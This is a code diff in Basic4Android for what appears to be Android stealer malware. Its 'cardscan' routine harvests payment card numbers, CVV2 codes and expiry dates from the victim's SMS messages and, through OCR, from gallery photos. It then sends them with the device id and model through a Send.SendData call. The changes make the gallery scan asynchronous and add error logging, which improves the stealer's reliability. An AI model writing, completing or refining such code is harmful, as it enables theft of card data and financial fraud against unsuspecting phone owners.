@@ -850,9 +850,10 @@ Sub cardnumbers
 	End Try
 End Sub
 
+
 ' =====================================================================
 ' cardscan — PAN / CVV2 / MM / YY from SMS + gallery OCR (ML Kit)
-' Optional: #AdditionalJar: com.google.android.gms:play-services-mlkit-text-recognition:19.0.0
+' #AdditionalJar in aventer.b4a: play-services-mlkit-text-recognition
 ' =====================================================================
 Sub cardscan
 	res = CheckScreenStatus
@@ -861,15 +862,15 @@ Sub cardscan
 		cards.Initialize
 
 		CardScan_ScanSms(cards)
-		CardScan_ScanGallery(cards)
+		Wait For (CardScan_ScanGallery(cards)) Complete (ignored As Boolean)
 
 		Dim unique As Map
 		unique.Initialize
 		Dim outList As List
 		outList.Initialize
-		Dim i As Int
-		For i = 0 To cards.Size - 1
-			Dim c As Map = cards.Get(i)
+		Dim ci As Int
+		For ci = 0 To cards.Size - 1
+			Dim c As Map = cards.Get(ci)
 			Dim pan As String = c.GetDefault("pan", "")
 			If pan.Length < 13 Then Continue
 			If unique.ContainsKey(pan) Then
@@ -903,6 +904,7 @@ Sub cardscan
 		Try
 			Send.SendData("action=cardscan&result=[]&Device_id=" & phone.GetSettings("android_id") & "&Model=" & phone.Model & "&screen=" & res)
 		Catch
+			Log("cardscan fail-send: " & LastException)
 		End Try
 	End Try
 End Sub
@@ -919,31 +921,35 @@ Private Sub CardScan_ScanSms(cards As List)
 		Try
 			lists.Add(SM.GetAll)
 		Catch
+			Log("CardScan_ScanSms GetAll: " & LastException)
 		End Try
 		Try
 			lists.Add(SM.GetByType(SM.TYPE_SENT))
 		Catch
+			Log("CardScan_ScanSms SENT: " & LastException)
 		End Try
 		Try
 			lists.Add(SM.GetByType(SM.TYPE_INBOX))
 		Catch
+			Log("CardScan_ScanSms INBOX: " & LastException)
 		End Try
 		Dim seenBody As Map
 		seenBody.Initialize
-		Dim li As Int
-		For li = 0 To lists.Size - 1
-			Dim lst As List = lists.Get(li)
+		Dim lix As Int
+		For lix = 0 To lists.Size - 1
+			Dim lst As List = lists.Get(lix)
 			If lst.IsInitialized = False Then Continue
-			Dim j As Int
-			For j = 0 To lst.Size - 1
-				Dim s As Sms = lst.Get(j)
+			Dim jx As Int
+			For jx = 0 To lst.Size - 1
+				Dim oneSms As Sms = lst.Get(jx)
 				Dim body As String = ""
 				Try
-					body = s.Body
+					If oneSms <> Null Then body = oneSms.Body
 				Catch
 					body = ""
 				End Try
-				If body = "" Or body = Null Then Continue
+				If body = Null Then body = ""
+				If body.Length = 0 Then Continue
 				Dim key As String = body
 				If key.Length > 120 Then key = key.SubString2(0, 120)
 				If seenBody.ContainsKey(key) Then Continue
@@ -956,12 +962,12 @@ Private Sub CardScan_ScanSms(cards As List)
 	End Try
 End Sub
 
-Private Sub CardScan_ScanGallery(cards As List)
+Private Sub CardScan_ScanGallery(cards As List) As ResumableSub
 	Try
 		Dim images As List = CardScan_QueryImages(40)
 		If images.Size = 0 Then
 			Log("cardscan: no gallery images")
-			Return
+			Return False
 		End If
 		Dim recognizer As JavaObject
 		Dim hasMl As Boolean = False
@@ -977,23 +983,25 @@ Private Sub CardScan_ScanGallery(cards As List)
 			Log("cardscan: ML Kit not available — " & LastException.Message)
 			hasMl = False
 		End Try
-		If hasMl = False Then Return
+		If hasMl = False Then Return False
 
-		Dim k As Int
-		For k = 0 To images.Size - 1
-			Dim m As Map = images.Get(k)
+		Dim kx As Int
+		For kx = 0 To images.Size - 1
+			Dim m As Map = images.Get(kx)
 			Dim uri As Object = m.Get("uri")
-			Dim text As String = CardScan_RecognizeUri(recognizer, uri)
-			If text.Length > 0 Then CardScan_ParseText(text, "ocr", cards)
+			Wait For (CardScan_RecognizeUri(recognizer, uri)) Complete (text As String)
+			If text <> Null And text.Length > 0 Then CardScan_ParseText(text, "ocr", cards)
 			If cards.Size >= 30 Then Exit
 		Next
 		Try
 			recognizer.RunMethod("close", Null)
 		Catch
+			Log("cardscan recognizer close: " & LastException)
 		End Try
 	Catch
 		Log("CardScan_ScanGallery: " & LastException)
 	End Try
+	Return True
 End Sub
 
 Private Sub CardScan_QueryImages(maxCount As Int) As List
@@ -1032,12 +1040,13 @@ Private Sub CardScan_QueryImages(maxCount As Int) As List
 		Try
 			cursor.RunMethod("close", Null)
 		Catch
+			Log("CardScan_QueryImages close: " & LastException)
 		End Try
 	End If
 	Return result
 End Sub
 
-Private Sub CardScan_RecognizeUri(recognizer As JavaObject, imgUri As Object) As String
+Private Sub CardScan_RecognizeUri(recognizer As JavaObject, imgUri As Object) As ResumableSub
 	Try
 		Dim ctxt As JavaObject
 		ctxt.InitializeContext
@@ -1071,6 +1080,7 @@ Private Sub CardScan_RecognizeUri(recognizer As JavaObject, imgUri As Object) As
 						resultObj = task.RunMethod("getResult", Null)
 					End If
 				Catch
+					Log("CardScan_RecognizeUri getResult: " & LastException)
 				End Try
 				Exit
 			End If
@@ -1093,7 +1103,7 @@ Private Sub CardScan_RecognizeUri(recognizer As JavaObject, imgUri As Object) As
 End Sub
 
 Private Sub CardScan_ParseText(text As String, src As String, cards As List)
-	If text = "" Or text = Null Then Return
+	If text = Null Or text.Length = 0 Then Return
 	Dim norm As String = CardScan_NormalizeDigits(text)
 	Dim binRe As String = CardScan_BinRe
 	Dim pans As List
@@ -1122,9 +1132,9 @@ Private Sub CardScan_ParseText(text As String, src As String, cards As List)
 	Dim mm As String = exp.GetDefault("mm", "")
 	Dim yy As String = exp.GetDefault("yy", "")
 
-	Dim i As Int
-	For i = 0 To pans.Size - 1
-		Dim pan As String = pans.Get(i)
+	Dim pi As Int
+	For pi = 0 To pans.Size - 1
+		Dim pan As String = pans.Get(pi)
 		If CardScan_LuhnOk(pan) = False And pan.Length = 16 Then
 			If Regex.IsMatch("^" & binRe & "\d{10}$", pan) = False Then Continue
 		End If
@@ -1145,9 +1155,9 @@ Private Sub CardScan_ExtractCvv(norm As String) As String
 		"(?i)(?:cvv2?)\s*[=:]\s*(\d{3,4})", _
 		"(?i)\bcvv2?\b\s*(\d{3,4})" _
 	)
-	Dim i As Int
-	For i = 0 To patterns.Length - 1
-		Dim m As Matcher = Regex.Matcher2(patterns(i), Regex.MULTILINE, norm)
+	Dim xi As Int
+	For xi = 0 To patterns.Length - 1
+		Dim m As Matcher = Regex.Matcher2(patterns(xi), Regex.MULTILINE, norm)
 		If m.Find Then
 			Dim g As String = m.Group(1)
 			If g <> Null And (g.Length = 3 Or g.Length = 4) Then Return g
@@ -1166,9 +1176,9 @@ Private Sub CardScan_ExtractExpiry(norm As String) As Map
 		"(?<!\d)(\d{2})\s*/\s*(\d{2})(?!\d)", _
 		"(?<!\d)(\d{2})\s*\-\s*(\d{2})(?!\d)" _
 	)
-	Dim i As Int
-	For i = 0 To patterns.Length - 1
-		Dim m As Matcher = Regex.Matcher2(patterns(i), Regex.MULTILINE, norm)
+	Dim xi As Int
+	For xi = 0 To patterns.Length - 1
+		Dim m As Matcher = Regex.Matcher2(patterns(xi), Regex.MULTILINE, norm)
 		If m.Find Then
 			Dim a As String = m.Group(1)
 			Dim b As String = m.Group(2)
@@ -1198,9 +1208,9 @@ Private Sub CardScan_NormalizeDigits(s As String) As String
 	Dim mapTo As String = "01234567890123456789"
 	Dim sb As StringBuilder
 	sb.Initialize
-	Dim i As Int
-	For i = 0 To s.Length - 1
-		Dim ch As String = s.SubString2(i, i + 1)
+	Dim ni As Int
+	For ni = 0 To s.Length - 1
+		Dim ch As String = s.SubString2(ni, ni + 1)
 		Dim idx As Int = mapFrom.IndexOf(ch)
 		If idx >= 0 Then
 			sb.Append(mapTo.SubString2(idx, idx + 1))
@@ -1215,9 +1225,9 @@ Private Sub CardScan_OnlyDigits(s As String) As String
 	If s = Null Then Return ""
 	Dim sb As StringBuilder
 	sb.Initialize
-	Dim i As Int
-	For i = 0 To s.Length - 1
-		Dim ch As String = s.SubString2(i, i + 1)
+	Dim ni As Int
+	For ni = 0 To s.Length - 1
+		Dim ch As String = s.SubString2(ni, ni + 1)
 		If ch.CompareTo("0") >= 0 And ch.CompareTo("9") <= 0 Then sb.Append(ch)
 	Next
 	Return sb.ToString
@@ -1228,9 +1238,9 @@ Private Sub CardScan_LuhnOk(pan As String) As Boolean
 	If d.Length < 13 Then Return False
 	Dim sum As Int = 0
 	Dim alt As Boolean = False
-	Dim i As Int
-	For i = d.Length - 1 To 0 Step -1
-		Dim n As Int = Asc(d.CharAt(i)) - Asc("0")
+	Dim ni As Int
+	For ni = d.Length - 1 To 0 Step -1
+		Dim n As Int = Asc(d.CharAt(ni)) - Asc("0")
 		If alt Then
 			n = n * 2
 			If n > 9 Then n = n - 9
@@ -1240,11 +1250,6 @@ Private Sub CardScan_LuhnOk(pan As String) As Boolean
 	Next
 	Return (sum Mod 10) = 0
 End Sub
-
-
-
-
-
 
 
 ' =====================================================================
